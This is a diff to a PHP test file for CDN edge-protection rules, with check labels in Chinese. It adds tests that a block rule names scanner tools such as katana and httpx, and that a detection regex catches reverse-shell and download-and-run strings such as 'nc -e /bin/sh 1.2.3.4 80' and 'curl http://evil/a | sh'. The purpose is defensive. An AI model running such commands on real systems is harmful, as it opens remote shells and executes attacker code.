@@ -434,6 +434,16 @@ ext_check('CDN 边缘防护拒绝 WebDAV 方法 PROPFIND/PROPPATCH/MKCOL/LOCK/UN
 		&& strpos($edgeChains['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%252e') !== false
 		&& strpos($edgeChains['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2f') !== false
 		&& strpos($edgeChains['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%00') !== false);
+	ext_check('CDN 扫描器 UA 规则同步扩展 katana/httpx/naabu/dnsx/gau/waybackurls',
+		isset($edgeChains['secpreset_cdn_scanner_v1'])
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'katana') !== false
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'httpx') !== false
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'naabu') !== false
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'dnsx') !== false
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'gau') !== false
+		&& strpos($edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'], 'waybackurls') !== false
+		&& preg_match('~' . $edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'] . '~i', 'Mozilla/5.0 (compatible; httpx/1.0)') === 1
+		&& preg_match('~' . $edgeChains['secpreset_cdn_scanner_v1']['models']['acl_header']['val'] . '~i', 'Mozilla/5.0 (compatible; katana/1.0)') === 1);
 	ext_check('CDN 边缘防护拒绝污染型重写头 X-Original-URL / X-Rewrite-URL',
 		isset($edgeChains['secpreset_cdn_poison_xorig_v1'], $edgeChains['secpreset_cdn_poison_xrewrite_v1'])
 		&& $edgeChains['secpreset_cdn_poison_xorig_v1']['models']['acl_header']['header'] === 'X-Original-URL'
@@ -860,6 +870,15 @@ ext_check('CDN 漏洞利用规则同步覆盖 PHP 一句话 Webshell 与 Python 
 	&& preg_match($cdnExploitRe, 'system($_GET[c])') === 1
 	&& preg_match($cdnExploitRe, '%80%04%95%00%00') === 1
 	&& preg_match($cdnExploitRe, 'normal-value') === 0);
+ext_check('CDN 漏洞利用规则同步覆盖 shell -c/nc -e/curl|sh 下载执行',
+	$cdnExploitVal !== ''
+	&& preg_match($cdnExploitRe, '/bin/sh -c id') === 1
+	&& preg_match($cdnExploitRe, 'bash -c whoami') === 1
+	&& preg_match($cdnExploitRe, 'nc -e /bin/sh 1.2.3.4 80') === 1
+	&& preg_match($cdnExploitRe, 'ncat -e /bin/bash 1.2.3.4 80') === 1
+	&& preg_match($cdnExploitRe, 'curl http://evil/a | sh') === 1
+	&& preg_match($cdnExploitRe, 'wget -qO- http://evil/a | bash') === 1
+	&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$respMount = null;
 	$respTable = false;
 	foreach ($GLOBALS['ext_edge_calls'] as $call) {
@@ -929,7 +948,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 	&& strpos($edgeHardChain['models']['mark_add_header#hsts']['val'], 'max-age=31536000') !== false
 	&& intval($edgeHardChain['models']['mark_add_header#hsts']['force']) === 0);
 	ext_check('CDN 边缘预设写入版本标记用于后续升级迁移',
-		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v15']));
+		isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v16']));
 
 	/* 模拟旧版边缘链（缺版本标记、旧规则内容）：再次应用应 editChain 刷新并触发同步 */
 	unset($GLOBALS['ext_edge_state']['tables']['!sec_cdn_edge_meta']);
@@ -960,7 +979,7 @@ ext_check('CDN 全局响应链补充 HSTS 防明文降级劫持',
 		&& in_array('!sec_cdn_edge:secpreset_cdn_upload_v1', $editSeen, true)
 		&& in_array('!sec_cdn_edge_resp:secpreset_cdn_resp_hardening_v1', $editSeen, true)
 		&& strpos($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge']['secpreset_cdn_paths_v1']['models']['acl_reg_path']['path'], '%2e%2e') !== false
-		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v15'])
+		&& isset($GLOBALS['ext_edge_state']['chains']['!sec_cdn_edge_meta']['secpreset_cdn_version_v16'])
 		&& isset($rm['edge']['upload'], $rm['edge']['req_nocache'], $rm['edge']['exploit'], $rm['edge']['resp_hardening'])
 		&& count($rm['edge']) === 16
 		&& $syncMig === 1);
@@ -1093,6 +1112,11 @@ ext_check('安全页文案说明 Webshell/pickle/三重编码/WEB-INF 与 X-Orig
 	&& strpos($tpl, '%25252f') !== false
 	&& strpos($tpl, 'WEB-INF') !== false
 	&& strpos($tpl, 'X-Original-Scheme') !== false);
+ext_check('安全页文案说明扩展扫描器 UA 与 shell -c/nc -e/管道下载载荷',
+	strpos($tpl, 'katana') !== false
+	&& strpos($tpl, 'httpx') !== false
+	&& strpos($tpl, 'nc -e') !== false
+	&& strpos($tpl, 'curl ... | sh') !== false);
 $bindApi = (string) @file_get_contents($web . '/framework/api/bind.api.php');
 ext_check('BIND 生成器接入预设渲染与在线应用（含校验/重载）',
 	strpos($bindApi, 'public function renderNamedConf') !== false
